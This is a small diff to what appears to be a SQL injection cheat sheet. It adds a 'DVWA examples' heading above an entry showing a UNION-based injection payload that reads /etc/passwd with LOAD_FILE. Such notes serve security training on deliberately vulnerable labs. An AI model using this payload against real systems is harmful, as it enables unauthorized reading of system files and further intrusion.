@@ -71,7 +71,9 @@ ps: This will divide by zero  if logged user is not "sa" or "dbo".
 
 _________________________________________________________________________
 
-** LFI via SQL injection**
+#DVWA examples
+
+**LFI via SQL injection**
 
 ```
 1' or 1 UNION SELECT user, LOAD_FILE('/etc/passwd') from users #
